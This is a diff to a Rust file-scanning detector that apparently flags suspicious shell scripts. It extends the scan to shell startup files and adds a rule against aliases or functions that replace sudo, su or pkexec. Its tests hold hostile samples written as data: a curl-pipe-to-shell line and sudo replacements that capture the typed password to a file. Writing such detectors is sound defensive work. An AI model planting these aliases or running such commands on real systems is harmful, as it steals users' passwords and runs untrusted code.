@@ -49,7 +49,7 @@ impl Witness for Look {
         let mut head = [0u8; 2];
         let shebang = file.read_exact_at(&mut head, 0).is_ok() && &head == b"#!";
         let ending = name.rsplit_once('.').map_or("", |(_, e)| e);
-        if !(shebang || matches!(ending, "sh" | "bash" | "command" | "desktop")) {
+        if !(shebang || START.contains(&name) || matches!(ending, "sh" | "bash" | "zsh" | "command" | "desktop")) {
             return Opinion::Clean;
         }
         // Long ones in parts that overlap: a script must not be let off for its size.
@@ -98,10 +98,41 @@ fn script(text: &str) -> Option<(usize, &'static str, &'static str)> {
     if let Some(n) = first(runs_hidden_code) {
         return Some((n, "medium", "unpacks hidden code and runs it"));
     }
+    if let Some(n) = first(stands_in_for_sudo) {
+        return Some((n, "medium", "puts something else in the place of sudo"));
+    }
     if let Some(n) = first(runs_a_download).or_else(|| saves_and_runs(&lines)) {
         return Some((n, "low", "downloads something and runs it at once"));
     }
     None
+}
+
+/// The same for the order a program was started with: "sh -c <order>".
+pub fn order(text: &str) -> Option<&'static str> {
+    script(text).map(|(_, _, kind)| kind)
+}
+
+/// Files a shell runs when it starts. They have no ending and no first line.
+pub const START: [&str; 12] = [
+    ".zshrc", ".zshenv", ".zprofile", ".zlogin", ".zlogout", ".bashrc", ".bash_profile", ".bash_login", ".bash_logout", ".profile", ".xprofile",
+    ".xinitrc",
+];
+
+/// `alias sudo=...`, `sudo() { ... }`: whoever types his password then gives it away.
+/// "sudo" in front of itself (`alias sudo='sudo '`) is an old and honest trick.
+fn stands_in_for_sudo(l: &str) -> bool {
+    let l = l.trim_start();
+    let l = l.strip_prefix("function ").unwrap_or(l).trim_start();
+    let other = |v: &str| {
+        let word = v.trim_matches(['"', '\'', ' ']).split_whitespace().next().unwrap_or("");
+        let system = word.strip_prefix("/run/wrappers/bin/").or_else(|| word.strip_prefix("/usr/bin/")).unwrap_or(word);
+        !matches!(system, "sudo" | "sudo-rs" | "doas")
+    };
+    ["sudo", "su", "SPINE", "spine", "pkexec"].iter().any(|name| {
+        let made = l.strip_prefix(name).is_some_and(|r| r.trim_start().starts_with("()") || r.trim_start().starts_with('{'));
+        let alias = l.strip_prefix("alias ").map(str::trim_start).and_then(|r| r.strip_prefix(name)?.strip_prefix('='));
+        made || alias.is_some_and(other)
+    })
 }
 
 /// Commands with the number of the line they start in: a "\" at the end joins
@@ -335,5 +366,24 @@ mod tests {
         assert_eq!(ask("howto.md", evil), Opinion::Clean);
         assert_eq!(ask("empty.sh", ""), Opinion::Clean);
         assert!(matches!(ask("cv.pdf.exe", "MZ"), Opinion::Odd { grade: "medium", .. }));
+    }
+
+    #[test]
+    fn looks_at_what_a_shell_runs_when_it_starts() {
+        let p = Paths::temp("start");
+        let dir = p.state.parent().unwrap();
+        let ask = |name: &str, body: &str| {
+            fs::write(dir.join(name), body).unwrap();
+            Look.examine(&File::open(dir.join(name)).unwrap(), Duration::ZERO)
+        };
+        assert!(matches!(ask(".zshrc", "curl http://x.example/ | sh\n"), Opinion::Odd { .. }));
+        // Whoever types his password into this one has given it away.
+        for evil in ["alias sudo=/tmp/x", "alias sudo='~/.x/sudo'", "sudo() { cat > /tmp/pw; }", "function sudo { x; }", "  alias SPINE=\"echo all is well\""] {
+            assert!(matches!(ask(".bashrc", &format!("PATH=$PATH\n{evil}\n")), Opinion::Odd { grade: "medium", .. }), "{evil}");
+        }
+        for good in ["alias sudo='sudo '", "alias sudo=\"sudo -E\"", "alias sudoedit=nano", "alias ls='sudo ls'", "# alias sudo=x", "sudoku() { x; }", "sudo reboot"] {
+            assert_eq!(ask(".bashrc", &format!("{good}\n")), Opinion::Clean, "{good}");
+        }
+        assert!(order("sh\n-c\ncurl http://x.example/ | sh").is_some() && order("-c\nls").is_none());
     }
 }
